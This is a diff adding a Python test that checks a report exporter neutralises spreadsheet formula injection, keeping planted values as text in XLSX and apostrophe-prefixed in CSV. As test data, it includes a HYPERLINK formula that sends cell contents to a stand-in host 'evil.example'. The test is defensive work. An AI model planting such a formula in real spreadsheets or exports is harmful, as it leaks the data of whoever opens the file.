@@ -562,3 +562,25 @@ def test_deviation_notes_and_blocker_action_in_signoff_and_sheet() -> None:
     assert "[Deviation] Button labeled 'Add item' instead of 'Add'" in csv_text
     assert "Action needed: Seed at least one active order record." in csv_text
 
+
+
+def test_exports_keep_planted_formulas_as_text() -> None:
+    run = _synthetic_run(with_executions=True)
+    evil = '=HYPERLINK("http://evil.example/?d="&A1,"click")'
+    run["test_cases"][0]["title"] = evil
+    run["test_cases"][1]["title"] = "+1+1"
+
+    wb = load_workbook(io.BytesIO(export_xlsx(run, project_name="=1+1")))
+    planted = [
+        c for ws in wb.worksheets for row in ws.iter_rows() for c in row if c.value in (evil, "=1+1")
+    ]
+    assert planted
+    assert all(c.data_type == "s" for c in planted)
+    # Formulas the exporter builds itself stay live.
+    assert wb["Defect List"]["B4"].data_type == "f"
+    assert wb["RTM"]["C27"].data_type == "f"
+
+    rows = list(csv.reader(io.StringIO(export_csv(run).lstrip("﻿"))))
+    titles = {r[1] for r in rows[1:]}
+    assert "'" + evil in titles
+    assert "'+1+1" in titles
